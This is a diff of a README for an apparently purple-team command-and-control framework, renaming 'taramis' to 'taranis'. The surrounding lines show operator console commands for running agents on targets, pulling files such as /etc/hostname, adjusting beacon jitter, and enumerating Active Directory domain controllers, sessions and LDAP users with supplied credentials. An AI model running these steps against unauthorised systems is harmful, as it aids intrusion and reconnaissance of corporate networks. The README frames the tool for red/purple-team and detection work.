@@ -57,7 +57,7 @@ re-runs the previous job). The `modules` command shows what the beacon
 process actually has loaded; directory listing, file reads and the recon
 builtins fork nothing. The server keeps the console listeners and the
 agents; you can run it headless (`--headless --ctl 9000`) and work from
-your own machine with `python3 server/taramis_client.py --port 9000`,
+your own machine with `python3 server/taranis_client.py --port 9000`,
 same commands, local files pushed to the server for you.
 
 ### Dynamic FFI, from a job, on the connected agent <a id="ffi"></a>
@@ -161,27 +161,27 @@ first one's socket.
 
 ```sh
 # one terminal: your console
-python3 server/taramis_server.py --port 9001
+python3 server/taranis_server.py --port 9001
 
 # the target: one binary, one line
-./mbc -n agents/taramis_agent.bc
+./mbc -n agents/taranis_agent.bc
 ```
 
 ```sh
-taramis> use 1
-taramis(1·linux)> runbc sysinfo
-taramis(1·linux)> runbc proc_list
-taramis(1·linux)> download /etc/hostname hostname.txt
-taramis(1·linux)> c2 jitter 400          # beacon now sleeps 0–800ms extra
+taranis> use 1
+taranis(1·linux)> runbc sysinfo
+taranis(1·linux)> runbc proc_list
+taranis(1·linux)> download /etc/hostname hostname.txt
+taranis(1·linux)> c2 jitter 400          # beacon now sleeps 0–800ms extra
 ```
 
 For directory recon the console carries AD-shaped builtins:
 
 ```sh
-taramis(1·linux)> dns _ldap._tcp.dc._msdcs.corp.local srv   # find the DCs
-taramis(2·win)>   ad dc                                      # DC + forest + sites
-taramis(2·win)>   ad sessions                                # who is connected now
-taramis(2·win)>   ldap ou=people,dc=corp,dc=local "(objectClass=person)" \
+taranis(1·linux)> dns _ldap._tcp.dc._msdcs.corp.local srv   # find the DCs
+taranis(2·win)>   ad dc                                      # DC + forest + sites
+taranis(2·win)>   ad sessions                                # who is connected now
+taranis(2·win)>   ldap ou=people,dc=corp,dc=local "(objectClass=person)" \
                          bind=corp\jdupont pass=...
 ```
 
@@ -211,7 +211,7 @@ runnable from the console by bare name.
 | piece | what it is |
 |---|---|
 | `src/` | C11 VM (stack, procs, typed config), hostcalls, platform layer |
-| `tools/` | `taramis_lang` compiler, `bcasm` assembler, debugger, test harnesses |
+| `tools/` | `taranis_lang` compiler, `bcasm` assembler, debugger, test harnesses |
 | `wrappers/` | the purple-team module pack |
 | `agents/` | the bytecode agent + server-side builtins |
 | `server/` | the operator console server (dynamic listeners, sqlite state, remote baking of configured agents), the operator client |
@@ -225,7 +225,7 @@ including an agent that re-points its C2 live), and the cross-build.
 
 ```sh
 bash tools/test_nonregression.sh
-python3 tools/test_taramis_e2e.py
+python3 tools/test_taranis_e2e.py
 ```
 
 Defenders: yes, read the source. Detection engineering against tooling
